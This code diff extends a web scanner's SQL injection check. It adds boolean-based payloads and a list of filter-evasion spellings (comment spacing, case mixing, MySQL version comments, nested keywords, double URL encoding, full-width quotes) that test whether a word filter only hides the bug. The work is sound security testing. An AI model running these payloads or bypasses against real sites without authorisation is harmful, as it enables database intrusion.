@@ -12,6 +12,8 @@ import random
 import re
 import time
 from html.parser import HTMLParser
+from typing import Callable
+from urllib.parse import quote
 
 from ..http import Response
 from ..models import Finding
@@ -20,6 +22,7 @@ from .base import Check, ScanContext, register
 from .errors import evaluated_identifier, new_error
 from .insertion import Point, PointCheck, baseline, describe, point_finding, send
 from .oob import listener_for
+from .perimeter import blocked
 
 RCE_VECTOR = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
 SQL_VECTOR = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N"
@@ -32,13 +35,27 @@ def _mid(low: int = 100, high: int = 900) -> int:
 
 # --- SQL ---------------------------------------------------------------------
 
+# Other ways to write the same SQL condition. Databases read them all; simple word filters do not.
+FILTER_SPELLINGS: tuple[tuple[str, Callable[[str], str]], ...] = (
+    ("mixed upper and lower case", lambda s: s.replace(" AND ", " aNd ")),
+    ("comments instead of spaces", lambda s: s.replace(" AND ", "/**/AND/**/")),
+    ("line breaks instead of spaces", lambda s: s.replace(" AND ", "\nAND\n")),
+    ("tabs and mixed case", lambda s: s.replace(" AND ", "\taNd\t")),
+    ("MySQL version comments", lambda s: s.replace(" AND ", " /*!50000AND*/ ")),
+    ("&& instead of AND", lambda s: s.replace(" AND ", " && ")),
+    ("LIKE instead of =", lambda s: s.replace("=", " LIKE ")),
+    ("a word that survives removal", lambda s: s.replace(" AND ", " ANANDD ")),
+    ("double URL encoding", lambda s: quote(s, safe="")),
+    ("a full-width quote", lambda s: s.replace("'", "\uff07")),
+)
+
 
 @register
 class SqlInjectionCheck(PointCheck):
     name = "sqli"
     bug_class = "injection.sql"
     risk = "active"
-    description = "SQL injection: database errors, true/false conditions, conditional errors, UNION reads, time delays and out-of-band callbacks, in every request part"
+    description = "SQL injection: database errors, true/false conditions, conditional errors, UNION reads, spellings that pass simple filters, time delays and out-of-band callbacks, in every request part"
 
     def probe(self, ctx: ScanContext, point: Point) -> Finding | None:
         base = baseline(ctx, point)
@@ -48,6 +65,7 @@ class SqlInjectionCheck(PointCheck):
             self._errors(ctx, point, base)
             or self._union(ctx, point, base)
             or self._boolean(ctx, point, base)
+            or self._filtered(ctx, point, base)
             or self._timed(ctx, point)
             or self._oob(ctx, point)
         )
@@ -80,6 +98,7 @@ class SqlInjectionCheck(PointCheck):
                 continue  # a stray quote changes nothing, so this quote does not reach a query
             attempts.append((f"{q}-quoted text", lambda n, m, q=q: f"{value}{q} AND {q}{n}{q}={q}{n}", lambda n, m, q=q: f"{value}{q} AND {q}{n}{q}={q}{m}"))
             if q == "'":
+                attempts.append(("bracketed text", lambda n, m: f"{value}') AND ('{n}'='{n}", lambda n, m: f"{value}') AND ('{n}'='{m}"))
                 attempts.append(("LIKE pattern", lambda n, m: f"{value}%' AND '{n}%'='{n}", lambda n, m: f"{value}%' AND '{n}%'='{m}"))
                 for join in ("||", "+"):
                     # The subquery only fails when the condition is false, so this works without any matching row.
@@ -90,6 +109,7 @@ class SqlInjectionCheck(PointCheck):
                     ))
         if re.fullmatch(r"-?\d+(\.\d+)?", value):
             attempts.append(("number", lambda n, m: f"{value} AND {n}={n}", lambda n, m: f"{value} AND {n}={m}"))
+            attempts.append(("number in brackets", lambda n, m: f"{value}) AND ({n}={n}", lambda n, m: f"{value}) AND ({n}={m}"))
         if _SORT_NAMES.search(point.name):
             attempts.append((
                 "ORDER BY column",
@@ -109,6 +129,29 @@ class SqlInjectionCheck(PointCheck):
                 f"A true or false condition inside {point.label} decides which page comes back ({context} context; {verdict.detail}). "
                 f"True: {describe(verdict.true_value)}. False: {describe(verdict.false_value)}.",
             )
+        return None
+
+    def _filtered(self, ctx: ScanContext, point: Point, base: Response) -> Finding | None:
+        """The same condition in other spellings, for sites where a word filter hides the bug instead of fixing it."""
+        value = point.value
+        number = bool(re.fullmatch(r"-?\d+(\.\d+)?", value))
+        plain = send(ctx, point, f"{value} AND 1=1" if number else f"{value}' AND '1'='1")
+        stopped = blocked(base, plain)
+        if ctx.quick or not (stopped or ctx.deep):
+            return None
+        for label, change in FILTER_SPELLINGS:
+            for text in (False, True) if number else (True,):
+                def build(n: int, m: int, text: bool = text, change=change) -> str:
+                    return change(f"{value}' AND '{n}'='{m}" if text else f"{value} AND {n}={m}")
+
+                verdict = boolean_oracle(ctx, point, lambda n, m: build(n, n), build)
+                if not verdict:
+                    continue
+                how = f"The plain test was stopped with status {plain.status}, but this spelling went through ({label}), so the filter does not protect the site." if stopped else f"It only works in this spelling: {label}."
+                return self._finding(
+                    point, "Blind SQL injection (boolean-based, past a filter)" if stopped else "Blind SQL injection (boolean-based)", "confirmed", [plain.evidence("plain test"), *verdict.evidence()], "boolean-based",
+                    f"A true or false condition inside {point.label} decides which page comes back ({verdict.detail}). {how} True: {describe(verdict.true_value)}. False: {describe(verdict.false_value)}.",
+                )
         return None
 
     def _timed(self, ctx: ScanContext, point: Point) -> Finding | None:
@@ -170,7 +213,12 @@ class SqlInjectionCheck(PointCheck):
                     continue
                 if mark not in clean(resp.body, payload).lower():
                     continue  # the marker is only our echoed payload, not a value the database returned
-                evidence = [base.evidence("original value"), resp.evidence(f"marker returned by the database: {payload}")]
+                # The same text with a misspelled SELECT: a database refuses it, a page that only repeats input does not.
+                typo = payload.replace("UNION SELECT", "UNION SELEKT")
+                refused = send(ctx, point, typo)
+                if mark in clean(refused.body, typo).lower() and not new_error("sql", refused.body, base.body)[0]:
+                    continue
+                evidence = [base.evidence("original value"), resp.evidence(f"marker returned by the database: {payload}"), refused.evidence(f"no marker when SELECT is misspelled: {typo}")]
                 version = self._union_version(ctx, point, prefix, count, pos, comment, evidence)
                 extra = f" The database even returned its version string: {version[:120]}." if version else ""
                 return self._finding(
@@ -188,7 +236,7 @@ class SqlInjectionCheck(PointCheck):
             nulls = ",".join(["NULL"] * count)
             for comment in ("-- -", "#", "-- "):
                 resp = send(ctx, point, f"{prefix} UNION SELECT {nulls} {comment}".rstrip())
-                if not resp.status or resp.status >= 500 or new_error("sql", resp.body, base.body)[0]:
+                if not resp.status or resp.status >= 500 or new_error("sql", resp.body, base.body)[0] or blocked(base, resp):
                     continue
                 # The lone-quote form must behave differently, so we know the value really reaches the query
                 # rather than every input returning the same page.
